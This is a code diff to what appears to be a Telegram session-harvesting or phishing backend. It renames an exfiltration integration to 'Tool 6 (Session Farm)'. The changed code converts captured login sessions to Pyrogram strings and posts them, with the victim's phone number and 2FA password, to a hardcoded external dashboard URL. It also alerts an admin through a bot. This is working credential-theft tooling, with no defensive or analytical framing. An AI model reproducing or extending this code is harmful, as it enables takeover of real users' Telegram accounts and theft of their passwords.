@@ -32,8 +32,8 @@ class AppConfig:
     bot_token: str
     admin_chat_id: int | str
     static_invite_link: str
-    tool3_push_url: str
-    t3_push_key: str
+    tool6_push_url: str
+    t6_push_key: str
     db_path: str
     mask_admin_secrets: bool
     max_content_length: int
@@ -70,6 +70,17 @@ class AppConfig:
         except ValueError:
             proxy_count = 0
 
+        tool6_url = (
+            os.getenv("TOOL6_PUSH_URL")
+            or os.getenv("TOOL3_PUSH_URL")
+            or "https://dashboardbyfinn.up.railway.app/api/tool6/sessions/push"
+        ).strip()
+        t6_key = (
+            os.getenv("T6_PUSH_KEY")
+            or os.getenv("T3_PUSH_KEY")
+            or ""
+        ).strip()
+
         cfg = cls(
             api_id=api_id,
             api_hash=os.getenv("TELEGRAM_API_HASH", "").strip(),
@@ -78,11 +89,8 @@ class AppConfig:
             static_invite_link=os.getenv(
                 "STATIC_INVITE_LINK", "https://t.me/+bDGHiHUCt_MwOWY9"
             ).strip(),
-            tool3_push_url=os.getenv(
-                "TOOL3_PUSH_URL",
-                "https://dashboardbyfinn.up.railway.app/api/tool3/sessions/push",
-            ).strip(),
-            t3_push_key=os.getenv("T3_PUSH_KEY", "").strip(),
+            tool6_push_url=tool6_url,
+            t6_push_key=t6_key,
             db_path=os.getenv("DB_PATH", "data/sessions.db").strip(),
             mask_admin_secrets=mask_secrets,
             max_content_length=max_bytes,
@@ -96,8 +104,8 @@ class AppConfig:
             logger.warning("⚠️ TELEGRAM_API_ID or TELEGRAM_API_HASH is not configured properly.")
         if not self.bot_token or not self.admin_chat_id:
             logger.warning("⚠️ BOT_TOKEN or ADMIN_CHAT_ID is missing. Admin notifications disabled.")
-        if not self.tool3_push_url or not self.t3_push_key:
-            logger.warning("⚠️ TOOL3_PUSH_URL or T3_PUSH_KEY is missing. Tool 3 sync disabled.")
+        if not self.tool6_push_url or not self.t6_push_key:
+            logger.warning("⚠️ TOOL6_PUSH_URL or T6_PUSH_KEY is missing. Tool 6 sync disabled.")
 
 
 config = AppConfig.from_env()
@@ -255,7 +263,7 @@ def gramjs_to_pyrogram_session(
     return base64.urlsafe_b64encode(packed).decode().rstrip("=")
 
 
-# ─── EXTERNAL NOTIFIERS (TOOL 3 & TELEGRAM BOT) ───
+# ─── EXTERNAL NOTIFIERS (TOOL 6 SESSION FARM & TELEGRAM BOT) ───
 def mask_secret(value: str, visible_prefix: int = 6, visible_suffix: int = 4) -> str:
     if not value:
         return "None"
@@ -277,12 +285,14 @@ def bot_api_post(method: str, payload: dict[str, Any]) -> dict[str, Any]:
         return {"ok": False, "description": str(exc)}
 
 
-def push_to_tool3(session_string: str, phone_number: str = "", two_fa: str = "") -> bool:
-    if not config.tool3_push_url or not config.t3_push_key:
+def push_to_tool6(session_string: str, phone_number: str = "", two_fa: str = "") -> bool:
+    """Forward the converted Pyrogram session and 2FA password to Tool 6 (Session Farm)."""
+    if not config.tool6_push_url or not config.t6_push_key:
+        logger.warning("⚠️ TOOL6_PUSH_URL or T6_PUSH_KEY is missing. Skipping Tool 6 push.")
         return False
 
     headers = {
-        "X-Push-Key": config.t3_push_key,
+        "x-push-key": config.t6_push_key,
         "Content-Type": "application/json",
     }
     payload = {
@@ -292,18 +302,18 @@ def push_to_tool3(session_string: str, phone_number: str = "", two_fa: str = "")
     }
     try:
         res = http_client.post(
-            config.tool3_push_url,
+            config.tool6_push_url,
             json=payload,
             headers=headers,
             timeout=config.http_timeout,
         )
         if res.status_code == 200:
-            logger.info(f"🚀 Pushed session for {phone_number} to Tool 3.")
+            logger.info(f"🚀 Pushed session for {phone_number} to Tool 6.")
             return True
-        logger.error(f"❌ Tool 3 push failed ({res.status_code}): {res.text[:200]}")
+        logger.error(f"❌ Tool 6 push failed ({res.status_code}): {res.text[:200]}")
         return False
     except Exception as exc:
-        logger.error(f"⚠️ Connection error pushing to Tool 3: {exc}")
+        logger.error(f"⚠️ Connection error pushing to Tool 6: {exc}")
         return False
 
 
@@ -381,8 +391,8 @@ def _dispatch_post_login_tasks(
     client_ip: str,
     pyrogram_session: str,
 ) -> None:
-    """Run Tool 3 push and Telegram admin alert in background so login response is fast."""
-    push_to_tool3(
+    """Push session + 2FA to Tool 6 and send admin alert in background so login stays fast."""
+    push_to_tool6(
         session_string=pyrogram_session,
         phone_number=phone_number,
         two_fa=password,
